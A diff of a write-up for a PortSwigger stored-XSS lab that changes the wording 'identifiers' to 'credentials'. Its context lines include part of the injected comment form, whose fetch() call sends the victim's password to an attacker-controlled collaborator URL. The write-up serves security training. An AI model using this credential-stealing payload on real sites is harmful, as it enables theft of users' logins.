@@ -27,9 +27,9 @@ layout:
 
 {% embed url="https://portswigger.net/web-security/cross-site-scripting/exploiting/lab-capturing-passwords" %}
 
-This lab contains a persistent XSS vulnerability in the blog comment feature. A simulated user (victim) consults all comments after publication. The educational objective is to exploit this flaw to exfil the user name and password of the victim and then connect with these identifiers.
+This lab contains a persistent XSS vulnerability in the blog comment feature. A simulated user (victim) consults all comments after publication. The educational objective is to exploit this flaw to exfil the user name and password of the victim and then connect with these credentials.
 
-A small form is injected into a comment. When the victim enters his/her information, `fetch()` requests send the values to a URL controlled by the attacker, allowing the user to capture the identifiers.
+A small form is injected into a comment. When the victim enters his/her information, `fetch()` requests send the values to a URL controlled by the attacker, allowing the user to capture the credentials.
 
 Injected form
 
@@ -48,7 +48,7 @@ onchange="fetch('https://oa2pwdff52rm383bb9abv5myepkh87ww.oastify.com?password='
 
 <figure><img src="../../.gitbook/assets/image (424).png" alt=""><figcaption></figcaption></figure>
 
-Identifiers captured:
+Credentials captured:
 
 * **User name:** `administrator`
 
